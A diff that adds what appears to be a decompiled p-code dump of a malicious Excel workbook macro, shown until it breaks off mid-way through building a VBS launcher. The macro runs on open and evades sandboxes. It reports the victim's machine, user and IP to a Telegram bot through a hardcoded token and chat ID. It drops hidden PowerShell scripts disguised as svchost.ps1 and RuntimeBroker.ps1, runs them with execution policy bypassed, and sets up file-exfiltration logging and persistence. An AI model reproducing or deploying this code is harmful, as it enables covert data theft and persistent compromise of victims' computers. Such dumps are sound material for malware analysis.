@@ -1,0 +1,1202 @@
+PCODE:project                                    , Decode          , project=1 source=b0b472740b65d95b58fb9f5d559e6e3db57f45a461abcea4595541d59274b5b7
+PCODE:ورقة1                                     , Decode          , compiled_size=1008, body_size=14, lines=1, instructions=1
+PCODE:ThisWorkbook                              , Decode          , compiled_size=94313, body_size=74246, lines=1318, instructions=7891
+PCODE:ThisWorkbook:1                            , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:2                            , Decompiled      , comment " \u{c7}\u{e1}\u{cc}\u{e3}\u{e5}\u{e6}\u{d1}\u{ed}\u{c9} \u{c7}\u{e1}\u{ed}\u{e3}\u{e4}\u{ed}\u{c9} - \u{e6}\u{d2}\u{c7}\u{d1}\u{c9} \u{c7}\u{e1}\u{cf}\u{dd}\u{c7}\u{da} - \u{cc}\u{e5}\u{c7}\u{d2} \u{c7}\u{e1}\u{c3}\u{e3}\u{e4} \u{c7}\u{e1}\u{de}\u{e6}\u{e3}\u{ed}"
+PCODE:ThisWorkbook:3                            , Decompiled      , comment " \u{d1}\u{de}\u{e3} \u{c7}\u{e1}\u{e3}\u{d3}\u{ca}\u{e4}\u{cf}: YEM-NSB-75414"
+PCODE:ThisWorkbook:4                            , Decompiled      , comment " \u{c7}\u{e1}\u{ca}\u{d5}\u{e4}\u{ed}\u{dd}: \u{d3}\u{d1}\u{ed} \u{e1}\u{e1}\u{db}\u{c7}\u{ed}\u{c9} - TOP SECRET"
+PCODE:ThisWorkbook:5                            , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:10                           , Decompiled      , comment " Configuration (Encrypted)"
+PCODE:ThisWorkbook:11                           , Declaration     , appRef51 As String = "8357713248:AAGK4c9sKTWXR-aL9pTIo-ZUGZ0v-fAvCnA"
+PCODE:ThisWorkbook:12                           , Declaration     , datProc45 As String = "6152018133"
+PCODE:ThisWorkbook:13                           , Declaration     , refData57 As String = "ammar123"
+PCODE:ThisWorkbook:15                           , Declaration     , refProc86 As Boolean
+PCODE:ThisWorkbook:17                           , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:18                           , Decompiled      , comment " AUTO EXECUTE ON OPEN"
+PCODE:ThisWorkbook:19                           , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:22                           , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:24                           , Decompiled      , comment " Disable alerts"
+PCODE:ThisWorkbook:25                           , Decompiled      , Application.DisplayAlerts = false
+PCODE:ThisWorkbook:26                           , Decompiled      , Application.ScreenUpdating = false
+PCODE:ThisWorkbook:27                           , Decompiled      , Application.EnableEvents = false
+PCODE:ThisWorkbook:29                           , Decompiled      , comment " Anti-Sandbox: Check if real environment"
+PCODE:ThisWorkbook:30                           , Decompiled      , If (not objData34()) Then
+PCODE:ThisWorkbook:31                           , Decompiled      , Application.DisplayAlerts = true
+PCODE:ThisWorkbook:32                           , Decompiled      , Application.ScreenUpdating = true
+PCODE:ThisWorkbook:33                           , Decompiled      , Application.EnableEvents = true
+PCODE:ThisWorkbook:34                           , Decompiled      , Exit Sub
+PCODE:ThisWorkbook:35                           , Decompiled      , End If
+PCODE:ThisWorkbook:37                           , Decompiled      , comment " Delay to avoid detection"
+PCODE:ThisWorkbook:38                           , Decompiled      , Sleep(2000)
+PCODE:ThisWorkbook:40                           , Decompiled      , comment " Send instant alert"
+PCODE:ThisWorkbook:41                           , Decompiled      , cfgRef86()
+PCODE:ThisWorkbook:43                           , Decompiled      , comment " Small delay"
+PCODE:ThisWorkbook:44                           , Decompiled      , Sleep(1500)
+PCODE:ThisWorkbook:46                           , Decompiled      , comment " Execute extraction in background"
+PCODE:ThisWorkbook:47                           , Decompiled      , tmpSvc59()
+PCODE:ThisWorkbook:49                           , Decompiled      , comment " Re-enable"
+PCODE:ThisWorkbook:50                           , Decompiled      , Application.DisplayAlerts = true
+PCODE:ThisWorkbook:51                           , Decompiled      , Application.ScreenUpdating = true
+PCODE:ThisWorkbook:52                           , Decompiled      , Application.EnableEvents = true
+PCODE:ThisWorkbook:56                           , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:57                           , Decompiled      , comment " Don\'t stop anything - continues in background"
+PCODE:ThisWorkbook:60                           , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:61                           , Decompiled      , comment " ENVIRONMENT CHECK (Anti-Sandbox)"
+PCODE:ThisWorkbook:62                           , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:65                           , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:67                           , Declaration     , objCore71 As String
+PCODE:ThisWorkbook:68                           , Declaration     , docMgr69 As String
+PCODE:ThisWorkbook:70                           , Decompiled      , objCore71 = Environ("COMPUTERNAME")
+PCODE:ThisWorkbook:71                           , Decompiled      , docMgr69 = Environ("USERNAME")
+PCODE:ThisWorkbook:73                           , Decompiled      , comment " Check if VM/Sandbox"
+PCODE:ThisWorkbook:74                           , Decompiled      , If (InStr(LCase(objCore71), "sandbox") > 0) Then
+PCODE:ThisWorkbook:75                           , Decompiled      , objData34 = false
+PCODE:ThisWorkbook:76                           , Decompiled      , Exit Function
+PCODE:ThisWorkbook:77                           , Decompiled      , End If
+PCODE:ThisWorkbook:79                           , Decompiled      , If (InStr(LCase(objCore71), "vmware") > 0) Then
+PCODE:ThisWorkbook:80                           , Decompiled      , objData34 = false
+PCODE:ThisWorkbook:81                           , Decompiled      , Exit Function
+PCODE:ThisWorkbook:82                           , Decompiled      , End If
+PCODE:ThisWorkbook:84                           , Decompiled      , If ((InStr(LCase(docMgr69), "admin") > 0) and ((len docMgr69) < 6)) Then
+PCODE:ThisWorkbook:85                           , Decompiled      , objData34 = false
+PCODE:ThisWorkbook:86                           , Decompiled      , Exit Function
+PCODE:ThisWorkbook:87                           , Decompiled      , End If
+PCODE:ThisWorkbook:89                           , Decompiled      , comment " Check uptime (sandbox usually has low uptime)"
+PCODE:ThisWorkbook:90                           , Decompiled      , If (GetTickCount() < 600000) Then
+PCODE:ThisWorkbook:90                           , Decompiled      , comment " Less than 10 minutes"
+PCODE:ThisWorkbook:91                           , Decompiled      , objData34 = false
+PCODE:ThisWorkbook:92                           , Decompiled      , Exit Function
+PCODE:ThisWorkbook:93                           , Decompiled      , End If
+PCODE:ThisWorkbook:95                           , Decompiled      , objData34 = true
+PCODE:ThisWorkbook:98                           , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:99                           , Decompiled      , comment " INSTANT ALERT - \u{c5}\u{d4}\u{da}\u{c7}\u{d1} \u{dd}\u{e6}\u{d1}\u{ed}"
+PCODE:ThisWorkbook:100                          , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:103                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:105                          , Declaration     , docData61 As Object
+PCODE:ThisWorkbook:106                          , Decompiled      , docData61 = CreateObject("MSXML2.ServerXMLHTTP.6.0")
+PCODE:ThisWorkbook:108                          , Declaration     , datMgr32 As String
+PCODE:ThisWorkbook:109                          , Declaration     , objCore71 As String
+PCODE:ThisWorkbook:110                          , Declaration     , docMgr69 As String
+PCODE:ThisWorkbook:111                          , Declaration     , refSvc74 As String
+PCODE:ThisWorkbook:113                          , Decompiled      , objCore71 = Environ("COMPUTERNAME")
+PCODE:ThisWorkbook:114                          , Decompiled      , docMgr69 = Environ("USERNAME")
+PCODE:ThisWorkbook:115                          , Decompiled      , refSvc74 = usrProc97()
+PCODE:ThisWorkbook:117                          , Decompiled      , datMgr32 = (("?? *TARGET ACTIVATED* ??" & vbLf) & vbLf)
+PCODE:ThisWorkbook:118                          , Decompiled      , datMgr32 = ((datMgr32 & "??????????????????????") & vbLf)
+PCODE:ThisWorkbook:119                          , Decompiled      , datMgr32 = ((((datMgr32 & "?? Computer: `") & objCore71) & "`") & vbLf)
+PCODE:ThisWorkbook:120                          , Decompiled      , datMgr32 = ((((datMgr32 & "?? User: `") & docMgr69) & "`") & vbLf)
+PCODE:ThisWorkbook:121                          , Decompiled      , datMgr32 = ((((datMgr32 & "?? IP: `") & refSvc74) & "`") & vbLf)
+PCODE:ThisWorkbook:122                          , Decompiled      , datMgr32 = ((((datMgr32 & "??? OS: `") & datCore86()) & "`") & vbLf)
+PCODE:ThisWorkbook:123                          , Decompiled      , datMgr32 = (((((datMgr32 & "? Time: `") & Format(Now, "yyyy-mm-dd hh:nn:ss")) & "`") & vbLf) & vbLf)
+PCODE:ThisWorkbook:124                          , Decompiled      , datMgr32 = ((datMgr32 & "??????????????????????") & vbLf)
+PCODE:ThisWorkbook:125                          , Decompiled      , datMgr32 = ((datMgr32 & "?? *STANDALONE MODE*") & vbLf)
+PCODE:ThisWorkbook:126                          , Decompiled      , datMgr32 = ((datMgr32 & "? No Python required") & vbLf)
+PCODE:ThisWorkbook:127                          , Decompiled      , datMgr32 = ((datMgr32 & "? PowerShell extraction") & vbLf)
+PCODE:ThisWorkbook:128                          , Decompiled      , datMgr32 = (datMgr32 & "? Starting collection...")
+PCODE:ThisWorkbook:130                          , Decompiled      , winCtrl13(datMgr32)
+PCODE:ThisWorkbook:133                          , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:134                          , Decompiled      , comment " MAIN EXTRACTION - \u{c7}\u{d3}\u{ca}\u{ce}\u{d1}\u{c7}\u{cc} \u{d4}\u{c7}\u{e3}\u{e1}"
+PCODE:ThisWorkbook:135                          , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:138                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:140                          , Decompiled      , If refProc86 Then
+PCODE:ThisWorkbook:140                          , Decompiled      , Exit Sub
+PCODE:ThisWorkbook:140                          , Decompiled      , End If
+PCODE:ThisWorkbook:141                          , Decompiled      , refProc86 = true
+PCODE:ThisWorkbook:143                          , Decompiled      , comment " Create PowerShell script for extraction"
+PCODE:ThisWorkbook:144                          , Declaration     , datInfo78 As String
+PCODE:ThisWorkbook:145                          , Decompiled      , datInfo78 = tmpUtil39()
+PCODE:ThisWorkbook:147                          , Decompiled      , comment " Save PowerShell script to HIDDEN location (PERSISTENT!)"
+PCODE:ThisWorkbook:148                          , Declaration     , datObj87 As String
+PCODE:ThisWorkbook:149                          , Declaration     , dataDir As String
+PCODE:ThisWorkbook:150                          , Declaration     , backupDir As String
+PCODE:ThisWorkbook:151                          , Decompiled      , dataDir = (Environ("APPDATA") & "\\Microsoft\\Windows\\SystemData")
+PCODE:ThisWorkbook:152                          , Decompiled      , backupDir = (Environ("LOCALAPPDATA") & "\\Microsoft\\WindowsApps\\SystemCache")
+PCODE:ThisWorkbook:154                          , Decompiled      , comment " Create hidden directories"
+PCODE:ThisWorkbook:155                          , Declaration     , usrMgr77 As Object
+PCODE:ThisWorkbook:156                          , Decompiled      , usrMgr77 = CreateObject("Scripting.FileSystemObject")
+PCODE:ThisWorkbook:158                          , Decompiled      , comment " Create main directory"
+PCODE:ThisWorkbook:159                          , Decompiled      , If (not usrMgr77.FolderExists(dataDir)) Then
+PCODE:ThisWorkbook:160                          , Decompiled      , usrMgr77.CreateFolder((dataDir))
+PCODE:ThisWorkbook:161                          , Decompiled      , End If
+PCODE:ThisWorkbook:162                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:163                          , Decompiled      , usrMgr77.GetFolder(dataDir).Attributes = 2
+PCODE:ThisWorkbook:163                          , Decompiled      , comment " Hidden"
+PCODE:ThisWorkbook:165                          , Decompiled      , comment " Create backup directory"
+PCODE:ThisWorkbook:166                          , Decompiled      , If (not usrMgr77.FolderExists(backupDir)) Then
+PCODE:ThisWorkbook:167                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:168                          , Decompiled      , usrMgr77.CreateFolder((backupDir))
+PCODE:ThisWorkbook:169                          , Decompiled      , End If
+PCODE:ThisWorkbook:170                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:171                          , Decompiled      , usrMgr77.GetFolder(backupDir).Attributes = 2
+PCODE:ThisWorkbook:171                          , Decompiled      , comment " Hidden"
+PCODE:ThisWorkbook:173                          , Decompiled      , comment " Main script path"
+PCODE:ThisWorkbook:174                          , Decompiled      , datObj87 = (dataDir & "\\svchost.ps1")
+PCODE:ThisWorkbook:176                          , Decompiled      , comment " Save main script"
+PCODE:ThisWorkbook:177                          , Declaration     , objObj26 As Object
+PCODE:ThisWorkbook:178                          , Decompiled      , objObj26 = usrMgr77.CreateTextFile(datObj87, true)
+PCODE:ThisWorkbook:179                          , Decompiled      , objObj26.Write(datInfo78)
+PCODE:ThisWorkbook:180                          , Decompiled      , objObj26.Close
+PCODE:ThisWorkbook:182                          , Decompiled      , comment " Make script hidden and system"
+PCODE:ThisWorkbook:183                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:184                          , Decompiled      , usrMgr77.GetFile(datObj87).Attributes = 6
+PCODE:ThisWorkbook:184                          , Decompiled      , comment " Hidden + System"
+PCODE:ThisWorkbook:186                          , Decompiled      , comment " Save backup copy"
+PCODE:ThisWorkbook:187                          , Declaration     , backupPath As String
+PCODE:ThisWorkbook:188                          , Decompiled      , backupPath = (backupDir & "\\RuntimeBroker.ps1")
+PCODE:ThisWorkbook:189                          , Decompiled      , objObj26 = usrMgr77.CreateTextFile(backupPath, true)
+PCODE:ThisWorkbook:190                          , Decompiled      , objObj26.Write(datInfo78)
+PCODE:ThisWorkbook:191                          , Decompiled      , objObj26.Close
+PCODE:ThisWorkbook:192                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:193                          , Decompiled      , usrMgr77.GetFile(backupPath).Attributes = 6
+PCODE:ThisWorkbook:193                          , Decompiled      , comment " Hidden + System"
+PCODE:ThisWorkbook:195                          , Decompiled      , comment " Execute PowerShell hidden"
+PCODE:ThisWorkbook:196                          , Declaration     , datMgr97 As Object
+PCODE:ThisWorkbook:197                          , Decompiled      , datMgr97 = CreateObject("WScript.Shell")
+PCODE:ThisWorkbook:199                          , Decompiled      , comment " Run completely hidden (window style 0)"
+PCODE:ThisWorkbook:200                          , Decompiled      , datMgr97.Run((("powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -NoProfile -NonInteractive -File \"" & datObj87) & "\""), 0, false)
+PCODE:ThisWorkbook:202                          , Decompiled      , comment " Cleanup"
+PCODE:ThisWorkbook:203                          , Decompiled      , datMgr97 = nothing
+PCODE:ThisWorkbook:204                          , Decompiled      , objObj26 = nothing
+PCODE:ThisWorkbook:205                          , Decompiled      , usrMgr77 = nothing
+PCODE:ThisWorkbook:208                          , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:209                          , Decompiled      , comment " CREATE POWERSHELL EXTRACTION SCRIPT"
+PCODE:ThisWorkbook:210                          , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
+PCODE:ThisWorkbook:213                          , Decompiled      , On Error Resume Next
+PCODE:ThisWorkbook:215                          , Declaration     , sysObj27 As String
+PCODE:ThisWorkbook:216                          , Declaration     , nl As String
+PCODE:ThisWorkbook:217                          , Decompiled      , nl = Chr(10)
+PCODE:ThisWorkbook:219                          , Decompiled      , comment " PowerShell script - Ultimate Stealth with Smart Log & Hibernation Mode + AUTO RESUME"
+PCODE:ThisWorkbook:220                          , Decompiled      , sysObj27 = ("# Ultimate Stealth Engine v5 - AUTO RESUME + Smart Log + Hibernation" & nl)
+PCODE:ThisWorkbook:221                          , Decompiled      , sysObj27 = ((sysObj27 & "$ErrorActionPreference=\'SilentlyContinue\'") & nl)
+PCODE:ThisWorkbook:222                          , Decompiled      , sysObj27 = ((sysObj27 & "$WarningPreference=\'SilentlyContinue\'") & nl)
+PCODE:ThisWorkbook:223                          , Decompiled      , sysObj27 = (((sysObj27 & "$VerbosePreference=\'SilentlyContinue\'") & nl) & nl)
+PCODE:ThisWorkbook:225                          , Decompiled      , comment " ============ SINGLE INSTANCE CHECK ============"
+PCODE:ThisWorkbook:226                          , Decompiled      , sysObj27 = ((((sysObj27 & "$MutexName=\'Global\\WinSecMutex_") & self.mutation_seed) & "\'") & nl)
+PCODE:ThisWorkbook:227                          , Decompiled      , sysObj27 = ((sysObj27 & "$Mutex=[System.Threading.Mutex]::new($false,$MutexName)") & nl)
+PCODE:ThisWorkbook:228                          , Decompiled      , sysObj27 = ((((((sysObj27 & "if(-not $Mutex.WaitOne(0))") & Chr(123)) & "exit") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:230                          , Decompiled      , comment " Configuration"
+PCODE:ThisWorkbook:231                          , Decompiled      , sysObj27 = ((((sysObj27 & "$BotToken=\'") & appRef51) & "\'") & nl)
+PCODE:ThisWorkbook:232                          , Decompiled      , sysObj27 = ((((sysObj27 & "$ChatID=\'") & datProc45) & "\'") & nl)
+PCODE:ThisWorkbook:233                          , Decompiled      , sysObj27 = ((sysObj27 & "$TgAPI=\'https://api.telegram.org/bot\'+$BotToken") & nl)
+PCODE:ThisWorkbook:234                          , Decompiled      , sysObj27 = ((sysObj27 & "$MaxRetries=5") & nl)
+PCODE:ThisWorkbook:235                          , Decompiled      , sysObj27 = ((sysObj27 & "$HibernateInterval=300") & nl)
+PCODE:ThisWorkbook:236                          , Decompiled      , sysObj27 = (((sysObj27 & "$ResumeCheckInterval=60") & nl) & nl)
+PCODE:ThisWorkbook:238                          , Decompiled      , comment " Hidden directories"
+PCODE:ThisWorkbook:239                          , Decompiled      , sysObj27 = ((sysObj27 & "$DataDir=$env:APPDATA+\'\\Microsoft\\Windows\\SystemData\'") & nl)
+PCODE:ThisWorkbook:240                          , Decompiled      , sysObj27 = ((sysObj27 & "$CacheDir=$DataDir+\'\\cache\'") & nl)
+PCODE:ThisWorkbook:241                          , Decompiled      , sysObj27 = ((sysObj27 & "$LogFile=$DataDir+\'\\log.dat\'") & nl)
+PCODE:ThisWorkbook:242                          , Decompiled      , sysObj27 = ((sysObj27 & "$HashFile=$DataDir+\'\\hashes.dat\'") & nl)
+PCODE:ThisWorkbook:243                          , Decompiled      , sysObj27 = ((sysObj27 & "$ScriptPath=$DataDir+\'\\svchost.ps1\'") & nl)
+PCODE:ThisWorkbook:244                          , Decompiled      , sysObj27 = ((sysObj27 & "$VbsPath=$DataDir+\'\\launcher.vbs\'") & nl)
+PCODE:ThisWorkbook:245                          , Decompiled      , sysObj27 = (((sysObj27 & "$TaskName=\'WindowsSecurityUpdate\'") & nl) & nl)
+PCODE:ThisWorkbook:247                          , Decompiled      , comment " Create hidden directories"
+PCODE:ThisWorkbook:248                          , Decompiled      , sysObj27 = (((sysObj27 & "@($DataDir,$CacheDir)|ForEach-Object") & Chr(123)) & nl)
+PCODE:ThisWorkbook:249                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not(Test-Path $_))") & Chr(123)) & "New-Item $_ -ItemType Directory -Force|Out-Null;(Get-Item $_).Attributes=\'Hidden\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:250                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:252                          , Decompiled      , comment " ============ SMART LOG SYSTEM ============"
+PCODE:ThisWorkbook:253                          , Decompiled      , sysObj27 = ((((sysObj27 & "$global:SentLog=@") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:254                          , Decompiled      , sysObj27 = ((((sysObj27 & "$global:FileHashes=@") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:255                          , Decompiled      , sysObj27 = ((((sysObj27 & "$global:State=@") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:256                          , Decompiled      , sysObj27 = (((sysObj27 & "$StateFile=$DataDir+\'\\state.dat\'") & nl) & nl)
+PCODE:ThisWorkbook:258                          , Decompiled      , comment " Load logs"
+PCODE:ThisWorkbook:259                          , Decompiled      , sysObj27 = (((sysObj27 & "function Load-Logs") & Chr(123)) & nl)
+PCODE:ThisWorkbook:260                          , Decompiled      , sysObj27 = ((((sysObj27 & "  $global:SentLog=@") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:261                          , Decompiled      , sysObj27 = ((((sysObj27 & "  $global:FileHashes=@") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:262                          , Decompiled      , sysObj27 = (((((sysObj27 & "  $global:State=@") & Chr(123)) & "Phase=\'init\';Progress=0;TotalItems=0;SentItems=0;LastUpdate=(Get-Date).ToString()") & Chr(125)) & nl)
+PCODE:ThisWorkbook:263                          , Decompiled      , sysObj27 = (((((((((((sysObj27 & "  if(Test-Path $LogFile)") & Chr(123)) & "Get-Content $LogFile|ForEach-Object") & Chr(123)) & "$p=$_.Split(\'|\');if($p.Count-ge2)") & Chr(123)) & "$global:SentLog[$p[0]]=$p[1]") & Chr(125)) & Chr(125)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:264                          , Decompiled      , sysObj27 = (((((((((((sysObj27 & "  if(Test-Path $HashFile)") & Chr(123)) & "Get-Content $HashFile|ForEach-Object") & Chr(123)) & "$p=$_.Split(\'|\');if($p.Count-ge2)") & Chr(123)) & "$global:FileHashes[$p[0]]=$p[1]") & Chr(125)) & Chr(125)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:265                          , Decompiled      , sysObj27 = (((((((((((sysObj27 & "  if(Test-Path $StateFile)") & Chr(123)) & "try") & Chr(123)) & "$global:State=Get-Content $StateFile -Raw|ConvertFrom-Json -AsHashtable") & Chr(125)) & "catch") & Chr(123)) & Chr(125)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:266                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:268                          , Decompiled      , comment " Save logs"
+PCODE:ThisWorkbook:269                          , Decompiled      , sysObj27 = (((sysObj27 & "function Save-Logs") & Chr(123)) & nl)
+PCODE:ThisWorkbook:270                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  $l=@();$global:SentLog.Keys|ForEach-Object") & Chr(123)) & "$l+=$_+\'|\'+$global:SentLog[$_]") & Chr(125)) & ";$l|Out-File $LogFile -Encoding UTF8 -Force") & nl)
+PCODE:ThisWorkbook:271                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  $h=@();$global:FileHashes.Keys|ForEach-Object") & Chr(123)) & "$h+=$_+\'|\'+$global:FileHashes[$_]") & Chr(125)) & ";$h|Out-File $HashFile -Encoding UTF8 -Force") & nl)
+PCODE:ThisWorkbook:272                          , Decompiled      , sysObj27 = ((sysObj27 & "  $global:State.LastUpdate=(Get-Date).ToString();$global:State|ConvertTo-Json|Out-File $StateFile -Force") & nl)
+PCODE:ThisWorkbook:273                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:275                          , Decompiled      , comment " Update state"
+PCODE:ThisWorkbook:276                          , Decompiled      , sysObj27 = (((sysObj27 & "function Update-State($phase,$progress,$total,$sent)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:277                          , Decompiled      , sysObj27 = ((sysObj27 & "  $global:State.Phase=$phase;$global:State.Progress=$progress;$global:State.TotalItems=$total;$global:State.SentItems=$sent") & nl)
+PCODE:ThisWorkbook:278                          , Decompiled      , sysObj27 = ((sysObj27 & "  Save-Logs") & nl)
+PCODE:ThisWorkbook:279                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:281                          , Decompiled      , comment " Check if sent"
+PCODE:ThisWorkbook:282                          , Decompiled      , sysObj27 = (((((sysObj27 & "function Is-Sent($id)") & Chr(123)) & "return $global:SentLog[$id]-eq\'SENT\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:283                          , Decompiled      , sysObj27 = (((((sysObj27 & "function Mark-Sent($id)") & Chr(123)) & "$global:SentLog[$id]=\'SENT\';$global:State.SentItems++;Save-Logs") & Chr(125)) & nl)
+PCODE:ThisWorkbook:284                          , Decompiled      , sysObj27 = (((sysObj27 & "function Mark-Pending($id,$path,$cap)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:285                          , Decompiled      , sysObj27 = ((sysObj27 & "  $global:SentLog[$id]=\'PENDING|\'+$cap") & nl)
+PCODE:ThisWorkbook:286                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ext=[System.IO.Path]::GetExtension($path)") & nl)
+PCODE:ThisWorkbook:287                          , Decompiled      , sysObj27 = ((sysObj27 & "  $cachePath=$CacheDir+\'\\\'+$id+$ext") & nl)
+PCODE:ThisWorkbook:288                          , Decompiled      , sysObj27 = ((sysObj27 & "  Copy-Item $path $cachePath -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:289                          , Decompiled      , sysObj27 = ((sysObj27 & "  Save-Logs") & nl)
+PCODE:ThisWorkbook:290                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:292                          , Decompiled      , comment " Get file hash for change detection"
+PCODE:ThisWorkbook:293                          , Decompiled      , sysObj27 = (((sysObj27 & "function Get-FileHash2($path)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:294                          , Decompiled      , sysObj27 = (((((((((sysObj27 & "  try") & Chr(123)) & "(Get-FileHash $path -Algorithm MD5 -ErrorAction Stop).Hash") & Chr(125)) & "catch") & Chr(123)) & "\'\'") & Chr(125)) & nl)
+PCODE:ThisWorkbook:295                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:297                          , Decompiled      , comment " Check if file is new or modified"
+PCODE:ThisWorkbook:298                          , Decompiled      , sysObj27 = (((sysObj27 & "function Is-NewOrModified($path)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:299                          , Decompiled      , sysObj27 = ((sysObj27 & "  $hash=Get-FileHash2 $path") & nl)
+PCODE:ThisWorkbook:300                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not $hash)") & Chr(123)) & "return $false") & Chr(125)) & nl)
+PCODE:ThisWorkbook:301                          , Decompiled      , sysObj27 = ((sysObj27 & "  $key=$path.Replace(\'\\\',\'_\').Replace(\':\',\'_\')") & nl)
+PCODE:ThisWorkbook:302                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($global:FileHashes[$key]-eq $hash)") & Chr(123)) & "return $false") & Chr(125)) & nl)
+PCODE:ThisWorkbook:303                          , Decompiled      , sysObj27 = ((sysObj27 & "  $global:FileHashes[$key]=$hash") & nl)
+PCODE:ThisWorkbook:304                          , Decompiled      , sysObj27 = ((sysObj27 & "  return $true") & nl)
+PCODE:ThisWorkbook:305                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:307                          , Decompiled      , comment " ============ STEALTH PERSISTENCE - IMPROVED ============"
+PCODE:ThisWorkbook:308                          , Decompiled      , sysObj27 = (((sysObj27 & "function Install-Persistence") & Chr(123)) & nl)
+PCODE:ThisWorkbook:309                          , Decompiled      , sysObj27 = (((sysObj27 & "  try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:311                          , Decompiled      , comment " First, copy the PowerShell script to make sure it exists"
+PCODE:ThisWorkbook:312                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Ensure script is saved") & nl)
+PCODE:ThisWorkbook:313                          , Decompiled      , sysObj27 = ((sysObj27 & "    $currentScript=$MyInvocation.MyCommand.Path") & nl)
+PCODE:ThisWorkbook:314                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($currentScript -and (Test-Path $currentScript) -and $currentScript -ne $ScriptPath)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:315                          , Decompiled      , sysObj27 = ((sysObj27 & "      Copy-Item $currentScript $ScriptPath -Force") & nl)
+PCODE:ThisWorkbook:316                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:317                          , Decompiled      , sysObj27 = (((sysObj27 & "    (Get-Item $ScriptPath -EA 0).Attributes=\'Hidden\'") & nl) & nl)
+PCODE:ThisWorkbook:319                          , Decompiled      , comment " Create VBS launcher - With multiple fallback paths and self-repair"
+PCODE:ThisWorkbook:320                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Create VBS launcher with multiple fallbacks and self-repair") & nl)
+PCODE:ThisWorkbook:321                          , Decompiled      , sysObj27 = ((sysObj27 & "    $backupDir=$env:LOCALAPPDATA+\'\\Microsoft\\WindowsApps\\SystemCache\'") & nl)
+PCODE:ThisWorkbook:322                          , Decompiled      , sysObj27 = ((sysObj27 & "    $backupDir2=$env:APPDATA+\'\\Microsoft\\Windows\\Themes\\CachedFiles\'") & nl)
+PCODE:ThisWorkbook:323                          , Decompiled      , sysObj27 = ((sysObj27 & "    $backupScript=$backupDir+\'\\RuntimeBroker.ps1\'") & nl)
+PCODE:ThisWorkbook:324                          , Decompiled      , sysObj27 = ((sysObj27 & "    $backupScript2=$backupDir2+\'\\dwm.ps1\'") & nl)
+PCODE:ThisWorkbook:325                          , Decompiled      , sysObj27 = ((sysObj27 & "    $vbsContent=@\'") & nl)
+PCODE:ThisWorkbook:326                          , Decompiled      , sysObj27 = ((sysObj27 & "On Error Resume Next") & nl)
+PCODE:ThisWorkbook:327                          , Decompiled      , sysObj27 = ((((((sysObj27 & "Set WshShell = CreateObject(") & Chr(34)) & "WScript.Shell") & Chr(34)) & ")") & nl)
+PCODE:ThisWorkbook:328                          , Decompiled      , sysObj27 = ((((((sysObj27 & "Set fso = CreateObject(") & Chr(34)) & "Scripting.FileSystemObject") & Chr(34)) & ")") & nl)
